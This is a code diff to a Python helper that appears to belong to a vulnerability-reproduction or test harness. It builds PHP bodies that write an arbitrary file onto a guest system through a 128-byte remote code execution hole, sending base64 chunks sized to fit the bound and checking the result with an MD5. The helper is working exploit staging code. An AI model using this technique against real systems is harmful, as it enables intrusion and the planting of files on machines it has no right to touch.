@@ -52,11 +52,22 @@ def staging_bodies(path, data):
     """Exploit bodies that append `data` to guest `path` through the 128-byte
     RCE (the #18 technique, duplicated locally: issue_018 cannot be imported
     without pulling its whole fixture stack). The final body returns the
-    staged file's md5 as a corruption check."""
+    staged file's md5 as a corruption check. The base64 chunk size is
+    computed from the path length so every body stays inside the same
+    128-byte application bound the #18 probe was sized against (a longer
+    path leaves fewer encoding bytes; #18's fixed 76 only fits a short
+    path) and kept at a multiple of 4 so every chunk decodes independently."""
+    bound = rce.MAX_BODY
+    prefix = f'file_put_contents("{path}",base64_decode("'
+    suffix = '"),8);'
+    fixed = len(prefix) + len(suffix)
+    chunk = ((bound - fixed - 1) // 4) * 4
+    launch.require(4 <= chunk <= bound, f'staging path {path} does not fit the app bound')
     encoded = base64.b64encode(data).decode('ascii')
     bodies = [f'unlink("{path}");'.encode()]
-    for chunk in [encoded[i:i + 76] for i in range(0, len(encoded), 76)]:
-        bodies.append(f'file_put_contents("{path}",base64_decode("{chunk}"),8);'.encode())
+    for c in [encoded[i:i + chunk] for i in range(0, len(encoded), chunk)]:
+        # The caller re-checks every body against the same bound.
+        bodies.append(f'{prefix}{c}{suffix}'.encode())
     bodies.append(f'echo md5_file("{path}");'.encode())
     return bodies
 
